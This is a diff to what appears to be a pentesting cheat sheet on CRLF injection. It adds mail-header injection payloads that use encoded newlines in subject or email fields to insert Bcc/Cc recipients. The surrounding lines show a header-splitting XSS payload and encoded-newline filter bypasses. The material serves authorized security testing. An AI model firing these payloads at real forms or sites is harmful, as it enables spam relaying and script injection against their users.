@@ -28,6 +28,13 @@ Body injection -> XSS (split headers, add length + HTML):
 %0d%0aContent-Length:35%0d%0aX-XSS-Protection:0%0d%0a%0d%0a23%0d%0a<svg%20onload=alert(document.domain)>%0d%0a0%0d%0a
 ```
 
+Mail headers (contact, invite, share and "send to a friend" forms: name, subject or sender goes into a mail's header):
+```
+subject=Hello%0d%0aBcc:%20second-address-of-yours@example.com
+email=first@example.com%0aCc:second@example.com
+```
+Proof: the mail arrives at your second address too. Only addresses of yours, one mail per try. JSON bodies: `\r\n` in the string.
+
 ## Bypasses
 - `\r`/`\n` filtered: try `%0d%0a`, `%0a`, `%0d`, `%23%0d%0a`, or just `%0a` (some stacks accept LF-only).
 - UTF-8 overlong / char-stripping (Firefox): `嘊` (`%E5%98%8A`) -> `%0A`, `嘍` (`%E5%98%8D`) -> `%0D`:
